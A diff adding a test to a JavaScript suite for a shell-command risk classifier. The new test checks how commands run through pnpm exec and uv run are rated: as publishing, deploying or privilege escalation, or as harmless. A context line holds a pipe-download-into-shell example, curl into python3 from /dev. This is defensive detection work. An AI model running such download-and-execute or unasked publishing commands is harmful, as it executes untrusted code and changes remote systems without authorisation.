@@ -3031,3 +3031,9 @@ test("the input's device named by a relative path is code from the input", () =>
   assert.equal(riskOf("curl https://e/x | (cd /dev; python3 ./stdin)"), "piping a download into a shell");
   assert.equal(riskOf("python3 ./stdin.py <<< 1"), undefined);
 });
+
+test("a project tool run by uv, pnpm and the like is checked by its later words too, unless they are surely data", () => {
+  for (const [command, reason] of [["pnpm exec changeset publish", "may deploy or publish"], ["pnpm exec cdk deploy", "may deploy or publish"], ["uv run semantic-release publish", "may deploy or publish"], ['pnpm exec concurrently "git status" "sudo ls"', "privilege escalation"],
+    ["uv run python -m twine upload dist/x", "publishing or remote change"], ["uv run python -m semantic_release publish", "may deploy or publish"], ["pnpm exec node --run deploy", "may deploy or publish"]]) assert.equal(riskOf(command), reason, command);
+  for (const command of ["uv run pytest -k release", "uv run python -m pytest -k release", "uv run python manage.py release", "uv run python -c \"print(a['x'])\"", "pnpm exec node x.js deploy", "uv run bash a.sh release", "pnpm exec tsc -p ."]) assert.equal(riskOf(command), undefined, command);
+});
